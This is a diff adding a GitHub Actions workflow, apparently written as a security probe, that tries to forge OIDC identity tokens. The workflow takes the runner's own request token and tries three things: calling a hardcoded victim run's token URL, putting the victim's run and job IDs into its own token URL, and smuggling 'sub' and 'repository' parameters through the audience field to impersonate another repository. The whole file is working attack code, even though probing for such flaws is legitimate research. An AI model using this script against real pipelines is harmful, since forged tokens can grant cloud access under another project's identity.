@@ -1,0 +1,49 @@
+name: oidc-att
+on: [push]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  forge:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/github-script@v7
+        env:
+          VIC_URL: https://run-actions-1-azure-eastus.actions.githubusercontent.com/50//idtoken/d2ce63cb-8173-8dc5-b28f-fc0230412583/776ebbed-1dcf-513e-a16e-4c2e077d2484?api-version=2.0
+          VIC_RUN: d2ce63cb-8173-8dc5-b28f-fc0230412583
+          VIC_JOB: 776ebbed-1dcf-513e-a16e-4c2e077d2484
+        with:
+          script: |
+            const myUrl = process.env.ACTIONS_ID_TOKEN_REQUEST_URL || '';
+            const t = process.env.ACTIONS_ID_TOKEN_REQUEST_TOKEN || '';
+            const rt = JSON.parse(Buffer.from(t.split('.')[1], 'base64url').toString());
+            core.info('MINHA_URL=' + myUrl);
+            core.info('MEU_SCP=' + String(rt.scp).slice(0, 320));
+            const show = (label, status, body) => {
+              let claims = null;
+              try { const j = JSON.parse(body); if (j.value) claims = JSON.parse(Buffer.from(j.value.split('.')[1], 'base64url').toString()); } catch (e) {}
+              if (claims) {
+                core.info(`${label} -> ${status} SUB=${claims.sub} REPO=${claims.repository} VIS=${claims.repository_visibility}`);
+              } else {
+                core.info(`${label} -> ${status} ${body.slice(0, 200)}`);
+              }
+            };
+            const mint = async (url, label) => {
+              const r = await fetch(url, { headers: { Authorization: 'Bearer ' + t } });
+              show(label, r.status, await r.text());
+            };
+            core.info('=== CONTROLE POSITIVO: minha URL, meu token ===');
+            await mint(myUrl + '&audience=ctrl-f766d8ed', 'minha URL');
+            core.info('=== FORJA 1: a URL DA VITIMA, com o MEU request token ===');
+            await mint(process.env.VIC_URL + '&audience=forja-f766d8ed', 'URL da vitima');
+            core.info('=== FORJA 2: meu host, com os ids DA VITIMA no caminho ===');
+            const u = new URL(myUrl);
+            const parts = u.pathname.split('/');
+            const i = parts.indexOf('idtoken');
+            parts[i + 1] = process.env.VIC_RUN; parts[i + 2] = process.env.VIC_JOB;
+            u.pathname = parts.join('/');
+            await mint(u.toString() + '&audience=forja2-f766d8ed', 'ids da vitima no meu host');
+            core.info('=== FORJA 3: audience com injecao, para tentar mexer no sub ===');
+            await mint(myUrl + '&audience=' + encodeURIComponent('x&sub=repo:guidotpy2/rt-victim'), 'audience com sub');
+            await mint(myUrl + '&audience=x&sub=' + encodeURIComponent('repo:guidotpy2/rt-victim:ref:refs/heads/main'), 'parametro sub extra');
+            await mint(myUrl + '&audience=x&repository=' + encodeURIComponent('guidotpy2/rt-victim'), 'parametro repository extra');
